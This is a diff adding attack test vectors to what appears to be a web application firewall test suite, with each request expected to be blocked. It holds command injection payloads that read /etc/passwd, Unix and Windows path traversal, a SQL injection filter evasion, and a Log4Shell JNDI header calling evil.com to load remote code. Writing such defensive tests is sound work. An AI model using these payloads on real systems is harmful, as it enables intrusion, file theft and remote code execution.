@@ -119,6 +119,63 @@ TEST_VECTORS = [
         "headers": {"Content-Type": "application/json"},
         "expected_code": 403,
         "description": "Arbitrary local file inclusion protocol vector"
+    },
+    # Command Injection (CMDI) Vectors
+    {
+        "category": "CMDI",
+        "method": "POST",
+        "path": "/ping",
+        "data": {"host": "127.0.0.1; cat /etc/passwd"},
+        "headers": {"Content-Type": "application/json"},
+        "expected_code": 403,
+        "description": "OS command injection via semicolon shell chaining"
+    },
+    {
+        "category": "CMDI",
+        "method": "POST",
+        "path": "/ping",
+        "data": {"host": "8.8.8.8 | whoami"},
+        "headers": {"Content-Type": "application/json"},
+        "expected_code": 403,
+        "description": "OS command injection via pipe execution"
+    },
+    # Path Traversal / LFI Vectors
+    {
+        "category": "PATH_TRAVERSAL",
+        "method": "GET",
+        "path": "/download?file=../../../../etc/passwd",
+        "data": None,
+        "headers": {},
+        "expected_code": 403,
+        "description": "Unix directory traversal LFI attack"
+    },
+    {
+        "category": "PATH_TRAVERSAL",
+        "method": "GET",
+        "path": "/download?file=..\\..\\..\\windows\\win.ini",
+        "data": None,
+        "headers": {},
+        "expected_code": 403,
+        "description": "Windows directory traversal LFI attack"
+    },
+    # Evasion & Virtual Patch Vectors
+    {
+        "category": "EVASION_SQLI",
+        "method": "GET",
+        "path": "/search?q=1'%20/*!50000UNION*/%20/*!50000SELECT*/%201,2,3--",
+        "data": None,
+        "headers": {},
+        "expected_code": 403,
+        "description": "MySQL conditional comment SQLi evasion"
+    },
+    {
+        "category": "VIRTUAL_PATCH",
+        "method": "GET",
+        "path": "/search?q=hello",
+        "data": None,
+        "headers": {"User-Agent": "${jndi:ldap://evil.com/Exploit}"},
+        "expected_code": 403,
+        "description": "Log4Shell CVE-2021-44228 JNDI header injection"
     }
 ]
 
